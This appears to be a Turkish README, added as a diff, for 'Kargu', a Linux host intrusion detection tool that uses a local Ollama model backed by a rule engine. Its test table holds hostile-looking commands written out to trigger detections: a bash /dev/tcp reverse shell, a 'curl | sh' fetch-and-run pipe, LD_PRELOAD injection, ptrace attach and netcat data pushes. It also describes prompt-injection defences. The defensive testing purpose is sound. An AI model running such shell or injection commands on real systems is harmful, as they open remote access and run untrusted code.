@@ -1,0 +1,284 @@
+# Kargu — koruma kalkanı
+
+Kargu, Linux iş istasyonları için host tabanlı bir saldırı algılama ve
+önleme kalkanıdır (HIDS/EDR). Açık portları süreçlerle eşler; dış
+bağlantıları, ters kabukları, takılan cihazları, `/tmp` ve İndirilenler'e
+düşen betikleri, şüpheli çalıştırmaları, ptrace/LD_PRELOAD enjeksiyonlarını,
+çekirdek modüllerini ve sysctl sertliğini izler. Her kritik olayda
+masaüstünde uyarır.
+
+Olaylar **yerel Ollama** modeline Türkçe açıklama ve risk skoru için
+sorulur. Model yanıt vermezse, zaman aşımına uğrarsa ya da hiç kurulu
+değilse **deterministik kural motoru** kesintisiz çalışır. Kullanıcıya
+giden uyarı hiçbir zaman YZ'yi beklemez.
+
+## 1. Mimari ve veri akışı
+
+```
+                      ┌────────────────────── kargud (root, systemd) ─────────────────────┐
+ çekirdek             │                                                                    │
+ ─────────            │  Algılayıcılar (her biri ayrı iş parçacığı)                       │
+ proc connector ──────┼─▶ surec    exec + ptrace olayları                                  │
+ NETLINK uevent ──────┼─▶ cihaz    USB/Thunderbolt/PCI/ağ arayüzü + sysfs                  │
+ /proc/net/* ─────────┼─▶ ag       port↔süreç, dış bağlantı, ters kabuk, DNS, trafik       │
+ inotify ─────────────┼─▶ dosya    /tmp, /dev/shm, İndirilenler, eklentiler, ld.so.preload │
+ fanotify (engelle) ──┼─▶ fanotify execve İZİN/RET (çekirdek bekler, YZ beklenmez)          │
+ /proc/sys, modules ──┼─▶ sertlik  sysctl sapması, yeni modül, kalkan bütünlüğü            │
+                      │        │ Olay{tür, özne, telemetri, işaretler}                     │
+                      │        ▼                                                           │
+                      │  kural motoru ── anında skor + açıklama + adımlar (deterministik)  │
+                      │        ▼                                                           │
+                      │  sıkıştırıcı ── tekrar birleştirme + tür başına kova + özet        │
+                      │        ├──────────▶ yayın (IPC) + /var/lib/kargu/olaylar.jsonl     │
+                      │        ▼ skor ≥ yz_esik                                            │
+                      │  YZ kuyruğu (16) ─▶ YZ iş parçacığı ─▶ Ollama /api/chat (yerel)    │
+                      │                        │ başarı: "guncelleme" (aynı olay kimliği)  │
+                      │                        │ hata/zaman aşımı/devre açık: sessiz,      │
+                      │                        │ kural sonucu geçerli                      │
+                      └────────────────────────┼───────────────────────────────────────────┘
+                                               ▼
+                         /run/kargu/kargu.sock (0660 root:kargu, SO_PEERCRED)
+                                               ▼
+                 kargu izle --bildirim (kullanıcı oturumu, ayrıcalıksız)
+                 → BacakOS compositor bildirimi (bacak-ipc) ya da notify-send
+```
+
+### Ayrıcalık ayrımı
+
+* **kargud** root olarak çalışır; yetkileri systemd'nin
+  `CapabilityBoundingSet` ayarıyla sınırlanır: NET_ADMIN, SYS_ADMIN,
+  SYS_PTRACE, DAC_*, KILL, CHOWN.
+  `ProtectSystem=strict` altında yalnız `/etc/kargu` ile `/var/lib/kargu`
+  yazılabilir.
+* **kargu** istemcisi ayrıcalıksızdır. Soket `0660 root:kargu` izniyle
+  açılır. Kimlik doğrulamayı çekirdek yapar: `SO_PEERCRED` uid ve pid'i
+  verir, grup bilgisi `/proc/<pid>/status` dosyasından okunur. Okuma için
+  `kargu`, eylem için `sudo` grubu gerekir; bu adlar `okuyucu_grubu` ve
+  `yonetici_grubu` ayarlarıyla değiştirilebilir. Paylaşılan bir sır yoktur,
+  dolayısıyla imza anahtarı da çalınamaz. "İmzalı IPC" yerine bu model
+  seçildi, çünkü yerel makinede çekirdeğin verdiği kimlikten daha güçlü
+  bir doğrulama yoktur.
+* **Eylemler** (süreç sonlandırma, cihaz engelleme, karantina, izin
+  listesine ekleme) hiçbir zaman kural ya da YZ kararıyla kendiliğinden
+  çalışmaz; yalnız önerilir ve kullanıcı ister. Hedefler sıkı doğrulanır:
+  pid 1 ve kalkan sonlandırılamaz, USB hedefi `1-2.3` biçiminde olmalıdır,
+  karantina yalnız `/tmp` ve `/home` altında yapılır.
+
+### YZ katmanı ve kural motoru
+
+| Durum | Davranış |
+|---|---|
+| Ollama yanıt verdi (≤ `yz_zaman_asimi_ms`) | `guncelleme` yayınlanır: Türkçe özet, neden ve adımlar |
+| Bağlantı reddedildi / zaman aşımı / bozuk JSON / HTTP hatası | Kural sonucu geçerli kalır; hata günlüğe ve `kargu durum` çıktısına yazılır |
+| Art arda `yz_hata_siniri` hata | Devre açılır; YZ `yz_bekleme_sn` boyunca hiç denenmez, sonra tek deneme yapılır |
+| YZ kuyruğu dolu (olay fırtınası) | O olay YZ'siz kalır, sayaç artar |
+| `yz_etkin = hayir` | Yalnız kural motoru çalışır |
+
+**İstem enjeksiyonuna karşı önlemler.** Komut satırları, dosya içerikleri
+ve cihaz adları saldırganın denetiminde olabilir. Bu yüzden:
+
+1. YZ şemaya bağlı JSON döndürmek zorundadır (Ollama `format`).
+2. Son skor `max(kural, yz)` olarak hesaplanır; YZ skoru yalnız
+   **yükseltebilir**. YZ kurala göre çok daha düşük risk görürse kuralın
+   açıklaması başta kalır, YZ'ninki "not" olarak eklenir.
+3. YZ eylem olarak yalnız izinli kodlardan birini seçebilir. Hedefi (pid,
+   yol, cihaz) her zaman kural motoru telemetriden verir. Kuralda karşılığı
+   olmayan bir YZ eylemi düşürülür.
+4. Denetim karakterleri temizlenir; böylece terminal kaçış dizileri
+   bildirime ya da terminale sızamaz.
+5. Telemetri makineden çıkmaz. Loopback dışındaki bir `yz_adres` ancak
+   `yz_uzak_izin = evet` ile kabul edilir.
+
+### Uyarı sıkıştırma (rate-limit / dedup)
+
+* **Tekrar birleştirme:** Aynı (tür, özne) çifti `tekrar_penceresi_sn`
+  içinde tekrar gelirse yayınlanmaz, yalnız sayılır. Önemi öncekinden
+  yüksekse hemen yayınlanır.
+* **Kova:** Yüksek önemin altındaki olaylar için tür başına jeton kovası
+  kullanılır. Yüksek ve Kritik olaylar kovaya hiç takılmaz.
+* **Özet:** Bastırılan her şey 10 sn'de bir "N kez daha tekrarlandı" ya
+  da "N düşük önemli olay bastırıldı" satırına dönüşür. Hiçbir sayaç
+  sessizce kaybolmaz.
+* **İstemci:** Aynı olay kimliği için YZ güncellemesi ikinci bir bildirim
+  üretmez; yalnız önem yükselirse yeni bildirim çıkar.
+
+### Hata toleransı (fail-safe / fail-closed)
+
+| Bileşen | Kargu çökerse / hata verirse |
+|---|---|
+| Kural motoru, algılayıcılar | systemd `Restart=always`, 1 sn sonra yeniden başlar |
+| fanotify (çalıştırma engeli) | **fail-open:** fd kapanır, çekirdek bekleyen tüm exec'lere izin verir. Karar hatasında da izin verilir; sistemin kilitlenmesi daha büyük bir risktir |
+| USB `engelle` | Düzgün kapanışta `authorized_default` eski değerine döner (fail-safe). Çökmede yeni USB cihazları yetkisiz kalır (**fail-closed**), servis hemen döner |
+| YZ | Her durumda kural motoru çalışır (yukarıdaki tablo) |
+| Taşma (proc connector ENOBUFS, inotify Q_OVERFLOW) | `kalkan.durum` olayı üretilir: kullanıcı kör noktadan haberdar olur |
+
+## 2. Dizin yapısı ve teknoloji
+
+```
+kargu/
+├── Cargo.toml              cargo-deb paket tanımı
+├── src/
+│   ├── lib.rs
+│   ├── ayar.rs             /etc/kargu/kargu.conf
+│   ├── olay.rs             Olay, Tür, Önem
+│   ├── kural.rs            deterministik motor: taban + işaret ağırlıkları, adımlar
+│   ├── yz.rs               Ollama istemcisi, JSON şeması, devre kesici, birleştirme
+│   ├── analiz.rs           hat: kural → sıkıştırma → yayın → YZ kuyruğu
+│   ├── sikistir.rs         tekrar birleştirme + kova + özet
+│   ├── portlar.rs          /proc/net/{tcp,udp}{,6} ↔ /proc/<pid>/fd eşlemesi
+│   ├── ag.rs               dinleyen port, dış bağlantı, ters kabuk, DNS, trafik
+│   ├── cihaz.rs            NETLINK_KOBJECT_UEVENT + sysfs, USB yetkilendirme
+│   ├── surec.rs            proc connector: exec + ptrace
+│   ├── dosya.rs            inotify: geçici dizinler, İndirilenler, eklentiler
+│   ├── fanotify.rs         FAN_OPEN_EXEC_PERM çalıştırma denetimi
+│   ├── tara.rs             durağan içerik / komut satırı kalıpları
+│   ├── sertlik.rs          sysctl profili, modül listesi, bütünlük
+│   ├── eylem.rs            süreç sonlandır, USB, karantina, izin
+│   ├── izin.rs             /etc/kargu/izinler.conf
+│   ├── ipc.rs              Unix soketi sunucusu + istemci yardımcıları
+│   ├── proc.rs, sha256.rs
+│   └── bin/{kargud,kargu}.rs
+└── paket/
+    ├── kargud.service          sistem servisi (yetki sınırlı)
+    ├── kargu-bildirim.service  kullanıcı servisi (masaüstü uyarıları)
+    ├── kargu.conf, izinler.conf, 99-kargu-sertlik.conf
+    └── debian/{postinst,prerm,postrm}
+```
+
+* **Dil:** Rust (std iş parçacıkları). Bağımlılık olarak yalnız
+  `serde_json` ve `libc` kullanılır.
+* **Çekirdek arayüzleri:** eBPF yerine çekirdeğin hazır arayüzleri
+  kullanılır: proc connector, uevent netlink, inotify ve fanotify. eBPF
+  için çekirdek başlıkları, BTF ya da clang gerekmez; 5.0 ve üstü her
+  Debian çekirdeğinde çalışır. eBPF'in ek getireceği şey `connect()` ve
+  `bind()` çağrılarını anında yakalamaktır. Kargu bunun yerine 2 sn'lik
+  `/proc/net` taramasıyla yetinir.
+* **YZ:** Ollama `/api/chat` (`stream:false`, `format` = JSON şeması,
+  `temperature 0`) kullanılır. Bağlantı HTTP/1.0'dır; Go sunucusu bu
+  sürümde parçalı (chunked) gövde göndermediği için HTTP istemci
+  kitaplığına gerek kalmaz.
+
+## 3. Kurulum
+
+```sh
+bash build-debs.sh                       # dist/amd64/kargu_0.1.0-1_amd64.deb
+sudo apt install ./dist/amd64/kargu_*.deb
+sudo adduser $USER kargu                 # postinst sudo grubunu kendiliğinden ekler
+# oturumu kapatıp açın → kargu-bildirim.service masaüstü uyarılarını başlatır
+
+# İsteğe bağlı yerel YZ:
+curl -fsSL https://ollama.com/install.sh -o ollama-kur.sh && less ollama-kur.sh && sh ollama-kur.sh
+ollama pull qwen2.5:3b
+kargu tara /etc/hostname --yz            # YZ yanıt veriyor mu?
+```
+
+Bilerek varsayılan olarak seçilen **güvenli ayarlar**: politikalar yalnız
+uyarır (`uyar`), YZ yalnız loopback adresine bağlanır, sysctl yalnız
+denetlenir. Kargu ilk açılışta o an takılı USB cihazlarını izin listesine
+ekler; böylece `engelle` politikasına geçildiğinde kendi klavyeniz
+engellenmez.
+
+## 4. Sertleştirme
+
+```sh
+kargu sertlik             # denetim (✔/✘ + açıklama)
+sudo kargu sertlestir     # şimdi uygula + /etc/sysctl.d/99-kargu.conf
+```
+
+Profil şu ayarları içerir: `kptr_restrict=2`, `dmesg_restrict=1`,
+`unprivileged_bpf_disabled=2`, `bpf_jit_harden=2`, `yama.ptrace_scope=1`,
+`randomize_va_space=2`, `perf_event_paranoid=3`, `kexec_load_disabled=1`,
+`ldisc_autoload=0`, `protected_{symlinks,hardlinks}=1`,
+`protected_fifos=2`, `protected_regular=2`, `suid_dumpable=0`, ayrıca
+ICMP yönlendirme, kaynak yönlendirme, rp_filter, syncookies ve martians
+ayarları.
+
+Bazı ayarlar **bilerek dışarıda bırakıldı**:
+
+* `unprivileged_userns_clone=0`: Chromium ve Firefox kum havuzunu bozar.
+* `modules_disabled=1`: geri alınamaz ve sürücü yüklemeyi kırar.
+* `io_uring_disabled`: bazı uygulamaları bozar.
+* `ptrace_scope=2`: hata ayıklamayı tamamen kapatır.
+
+Kargud sapmaları 60 sn'de bir denetler. Uygun bir değer zayıflatılırsa
+`sertlik.sapma` olayı üretir.
+
+**Kalkanın kendini koruması:**
+
+* Dosyalar root'a aittir: `/etc/kargu` 0755, soket 0660, durum dizini
+  0700.
+* Servis `OOMScoreAdjust=-900` ve `Restart=always` ile çalışır.
+* `kargud`, `kargu`, servis birimi ve ayar dosyasının SHA-256 özetleri
+  izlenir; değişirse `kalkan.durum` olayı üretilir.
+* Kargud'a ptrace ile bağlanma girişimi `kalkan_hedef` işaretiyle kritik
+  olaydır.
+* `systemctl stop kargud` komutunu içeren betikler `savunma_atlatma`
+  işareti alır.
+* Root bir saldırgan servisi her zaman durdurabilir. Bu durumda istemci
+  "koruma kapalı" bildirimi gösterir. Daha sıkı bir ortam isteyenler
+  `chattr +i /etc/kargu/*` ve `RefuseManualStop=yes` kullanabilir; bunlar
+  paket güncellemesini zorlaştırdığı için varsayılan değildir.
+
+## 5. Politikalar
+
+```ini
+usb_politika = engelle            # izin listesi dışındaki yeni USB cihazı yetkisiz kalır
+calistirma_politikasi = engelle   # /tmp, /dev/shm, İndirilenler ve kritik kalıplı betikler çalışmaz
+```
+
+Engellenen dosya için olay şu iki adımı önerir:
+`kargu eylem karantina <yol>` ya da
+`kargu eylem izin_listesine_ekle "dosya <sha256>"`. İzin verdikten sonra
+dosyayı yeniden çalıştırın. Bu, "kullanıcı onayı bekle" akışıdır: çekirdek
+exec'i kullanıcıyı beklerken askıda tutmaz, çünkü bu sistemi kilitler.
+
+> `engelle` kipinde AppImage'lar `/tmp/.mount_*` altından çalıştığı için
+> engellenir. Güvendiğiniz AppImage için `dosya <sha256>` izni gerekir.
+
+## 6. Test: olayları canlandırma
+
+Bir terminalde `kargu izle` çalışırken başka bir terminalde aşağıdakileri
+deneyin.
+
+| Senaryo | Komut | Beklenen olay |
+|---|---|---|
+| Yeni dinleyen port | `python3 -m http.server 8765` | `ag.yeni_dinleyen_port` (0.0.0.0 → yüksek) |
+| Olağan dışı dış bağlantı | `nc -v 1.1.1.1 4444` | `ag.yeni_dis_baglanti` (+olağan dışı port) |
+| Ters kabuk (kendi makinenizde) | `nc -lvp 4444` ve `bash -c 'bash -i >& /dev/tcp/127.0.0.2/4444 0>&1'`* | `surec.supheli_calistirma` (dev_tcp) |
+| Riskli betik indirme | `printf '#!/bin/sh\ncurl x \| sh\n' > ~/İndirilenler/a.sh` | `dosya.tehlikeli` |
+| /dev/shm'den çalıştırma | `cp /bin/true /dev/shm/x && /dev/shm/x` | `surec.supheli_calistirma` (gecici_dizin) |
+| curl \| sh | `curl -s https://example.com \| sh` | `curl_pipe_sh` (boru zinciri) |
+| LD_PRELOAD | `LD_PRELOAD=/tmp/x.so ls` | `surec.ld_preload` |
+| ptrace | `sleep 100 & gdb -p $!` | ptrace_scope=1'de reddedilir; root'la → `surec.ptrace` |
+| Modül | `sudo modprobe dummy` | `cekirdek.modul` (exec + /proc/modules) |
+| USB | Tanımadığınız bir USB bellek ya da klavye takın | `cihaz.takildi` (HID + depolama → kritik) |
+| Ağ adaptörü | USB Ethernet takın, ya da `sudo ip link add k0 type dummy` (sanal olanlar atlanır) | `cihaz.takildi` (ag_adaptoru) |
+| Trafik sıçraması | `dd if=/dev/urandom bs=1M count=500 \| nc <yerel-ağ-ip> 9000` | `ag.trafik_sicramasi` |
+| Sertlik gerilemesi | `sudo sysctl kernel.kptr_restrict=0` | 60 sn içinde `sertlik.sapma` |
+| YZ yedeği | `sudo systemctl stop ollama`, sonra herhangi bir senaryo | kural sonucu anında gelir; `kargu durum` → devre açık |
+
+\* Loopback'e açılan ters kabuk bilerek `ag.ters_kabuk` sayılmaz (loopback
+bağlantıları atlanır). Komut satırındaki `/dev/tcp` kalıbı yine de kritik
+olay üretir. Gerçek `ag.ters_kabuk` için yerel ağdaki başka bir makinede
+`nc -lvp 4444` çalıştırın.
+
+Çevrimdışı birim testleri: `cargo test`. Bu testler sahte bir Ollama
+sunucusuyla zaman aşımını, devre kesiciyi, YZ'nin skoru düşürememesini,
+eylem hedeflerinin kuraldan gelmesini, uevent/proc connector
+ayrıştırmasını, `/proc/net` ayrıştırmasını, sıkıştırmayı ve fanotify
+kararlarını doğrular.
+
+## 7. Varsayımlar ve sınırlar
+
+* **ASN/ülke bilgisi yok:** Çevrimdışı bir GeoIP veri tabanı paketlenmedi.
+  "Olağan dışı hedef" kavramı şu üç işaretle anlatılır: genel internet,
+  olağan dışı port ve daha önce dışarı çıkmamış süreç.
+* **DNS tüneli:** Paket yakalama yapılmaz. Yalnız sistem çözümleyicisini
+  atlayan DNS (53/853) yakalanır.
+* **Bağlantı taraması 2 sn aralıklıdır:** Bu süreden kısa ömürlü bir
+  bağlantı kaçabilir. Komutun kendisi exec anında görülür.
+* **inotify yazan süreci söylemez:** Dosya olayında süreç bilgisi yoktur;
+  süreç bilgisi dosya çalıştırıldığında exec ve fanotify olaylarından gelir.
+* **Grafik panel yok:** Bu sürümde yalnız `kargu izle`, masaüstü bildirimi
+  ve JSON olay günlüğü var (`/var/lib/kargu/olaylar.jsonl`). IPC protokolü
+  satır başına bir JSON olduğundan bir GTK4 paneli doğrudan bağlanabilir.
